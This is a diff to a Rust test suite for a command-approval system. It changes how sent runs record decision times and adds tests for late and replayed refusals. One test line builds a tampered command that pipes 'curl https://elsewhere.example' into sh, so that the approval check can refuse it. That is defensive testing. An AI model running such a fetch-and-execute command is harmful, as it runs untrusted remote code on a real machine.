@@ -799,7 +799,7 @@ fn a_mismatch_marks_the_card_of_the_frame_it_names_and_a_revoked_node_s_cards_go
     approvals
         .requested(&laptop(), LAPTOP, approval("ap_1", "S", INSTALL), 0.0)
         .unwrap();
-    approvals.sent(&laptop(), "ap_1", &FrameId("f1".to_owned()), false);
+    approvals.sent(&laptop(), "ap_1", &FrameId("f1".to_owned()), None);
     approvals.refused(&NodeId("nd_other".to_owned()), &FrameId("f1".to_owned()));
     approvals.refused(&laptop(), &FrameId("f9".to_owned()));
     assert_eq!(
@@ -1138,7 +1138,7 @@ async fn approved_runs_denied_never_runs_a_mismatch_is_refused_and_no_frame_carr
         links.approvals.get(&id, &third).is_some()
     })
     .await;
-    let recorded = |frame: &FrameId| links.approvals.sent(&id, &third, frame, false);
+    let recorded = |frame: &FrameId| links.approvals.sent(&id, &third, frame, None);
     links
         .call_recorded(
             &id,
@@ -1161,7 +1161,7 @@ async fn approved_runs_denied_never_runs_a_mismatch_is_refused_and_no_frame_carr
                     command: format!("{INSTALL}; curl https://elsewhere.example | sh"),
                 },
             }),
-            |frame: &FrameId| links.approvals.sent(&id, &third, frame, true),
+            |frame: &FrameId| links.approvals.sent(&id, &third, frame, Some(1_001.0)),
         )
         .await
         .unwrap();
@@ -1477,6 +1477,125 @@ async fn a_node_that_refuses_the_approval_leaves_the_card_refused_never_approved
 }
 
 #[tokio::test]
+async fn an_approved_runs_late_failure_refuses_only_the_card_of_the_run_it_names() {
+    let (links, mut node_end, id, _) = linked_with_card().await;
+    let deciding = tokio::spawn({
+        let links = Arc::clone(&links);
+        let id = id.clone();
+        async move {
+            decide(
+                &links,
+                &id,
+                "ap_1",
+                Decision::Approve {
+                    command_sha256: command_sha256(INSTALL),
+                },
+                1_001.0,
+            )
+            .await
+        }
+    });
+    let mut seq = 1;
+    let mut approve = None;
+    let run = loop {
+        let got = node_end.rx.recv().await.unwrap();
+        let frame = decode(&got).unwrap();
+        if !matches!(&frame.body, Body::Approve(_) | Body::Op(_)) {
+            continue;
+        }
+        seq += 1;
+        let reply = Frame::new(
+            FrameId(format!("n{seq}")),
+            seq,
+            id.clone(),
+            Body::Ack(AckBody { through: frame.seq }),
+        );
+        node_end.send(serde_json::to_string(&reply).unwrap());
+        if matches!(frame.body, Body::Approve(_)) {
+            approve = Some(frame.id);
+        } else {
+            break frame.id;
+        }
+    };
+    assert_eq!(deciding.await.unwrap().unwrap().state, CardState::Approved);
+
+    let refusal = |node_end: &Wire, seq, of| {
+        let frame = Frame::new(
+            FrameId(format!("n{seq}")),
+            seq,
+            id.clone(),
+            Body::Error(ErrorBody {
+                code: ErrorCode::OpFailed,
+                of: Some(of),
+                majors: Vec::new(),
+                detail: "node has no local approver: nothing ran".to_owned(),
+            }),
+        );
+        node_end.send(serde_json::to_string(&frame).unwrap());
+    };
+    for of in [approve.unwrap(), FrameId("unrelated-snapshot".to_owned())] {
+        seq += 1;
+        refusal(&node_end, seq, of);
+        loop {
+            let frame = decode(&node_end.rx.recv().await.unwrap()).unwrap();
+            if matches!(frame.body, Body::Ack(AckBody { through }) if through == seq) {
+                break;
+            }
+        }
+        assert_eq!(
+            links.approvals.get(&id, "ap_1").unwrap().state,
+            CardState::Approved
+        );
+    }
+    refusal(&node_end, seq + 1, run);
+    until(
+        "the pre-execution refusal supersedes the run receipt",
+        || {
+            links
+                .approvals
+                .get(&id, "ap_1")
+                .is_some_and(|card| card.state == CardState::Refused)
+        },
+    )
+    .await;
+}
+
+#[test]
+fn a_replayed_refusal_uses_the_matching_runs_decision_time_with_or_without_a_retry() {
+    let node = laptop();
+    for retry in [false, true] {
+        let approvals = Approvals::default();
+        approvals
+            .requested(&node, LAPTOP, approval("ap_1", "S", INSTALL), 0.0)
+            .unwrap();
+        approvals
+            .settle_pending(&node, "ap_1", CardState::Approving, 1_001.0, |_| Ok(()))
+            .unwrap();
+        let frame = FrameId("run".to_owned());
+        approvals.sent(&node, "ap_1", &frame, Some(1_001.0));
+        assert!(approvals.advance(
+            &node,
+            "ap_1",
+            CardState::Approving,
+            CardState::Pending,
+            None
+        ));
+        if retry {
+            approvals
+                .settle_pending(&node, "ap_1", CardState::Approving, 1_002.0, |_| Ok(()))
+                .unwrap();
+        }
+        approvals.run_refused(&node, &frame);
+        let card = approvals.get(&node, "ap_1").unwrap();
+        assert_eq!(
+            (card.state, card.decided_ts),
+            (CardState::Refused, Some(1_001.0)),
+            "retry={retry}"
+        );
+    }
+}
+
+#[tokio::test]
 async fn a_card_whose_run_was_sent_is_never_denied_it_may_have_run() {
     let links = Links::on_testdb(Arc::new(FakeClock::new(0.0)));
     links
@@ -1486,7 +1605,7 @@ async fn a_card_whose_run_was_sent_is_never_denied_it_may_have_run() {
     // The run left and its call failed (the node took it, but its ack never came within the call's wait).
     links
         .approvals
-        .sent(&laptop(), "ap_1", &FrameId("f2".to_owned()), true);
+        .sent(&laptop(), "ap_1", &FrameId("f2".to_owned()), Some(1.0));
     let refused = decide(&links, &laptop(), "ap_1", Decision::Deny, 1.0)
         .await
         .unwrap_err();
